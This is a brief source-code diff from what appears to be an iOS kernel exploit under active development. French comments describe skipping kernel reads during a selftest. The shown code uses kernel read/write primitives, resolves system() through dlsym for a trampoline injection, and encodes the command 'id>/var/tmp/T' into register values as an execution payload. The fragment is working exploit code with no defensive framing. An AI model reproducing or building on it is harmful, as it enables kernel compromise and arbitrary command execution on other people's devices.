@@ -2897,7 +2897,9 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                 : dlsym(RTLD_DEFAULT, trampName);
             uint64_t systemAddr =
                 ((uint64_t)(uintptr_t)sy) & 0x7fffffffffULL;
-            if (canInject) {
+            // v252 : en selftest, on saute les lectures VIVANT et q0/q1
+            // pour economiser 3 ops ANE (budget=42, marge critique)
+            if (canInject && !trampSelftest) {
                 uint64_t svNow = 0;
                 if (sR(bTh + 0x108, &svNow, 8) != KRWStatusOK ||
                     dec39(svNow) != bSaved) {
@@ -2917,7 +2919,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                 canInject = NO;
             }
             uint64_t q0 = 0, q1 = 0;
-            if (canInject) {
+            if (canInject && !trampSelftest) {
                 if (sR(bSaved + 0x98, &q0, 8) == KRWStatusOK) s42++;
                 if (sR(bSaved + 0xa0, &q1, 8) == KRWStatusOK) s42++;
                 // « id>/var/tmp/T » : q0 = 2f7261762f3e6469,
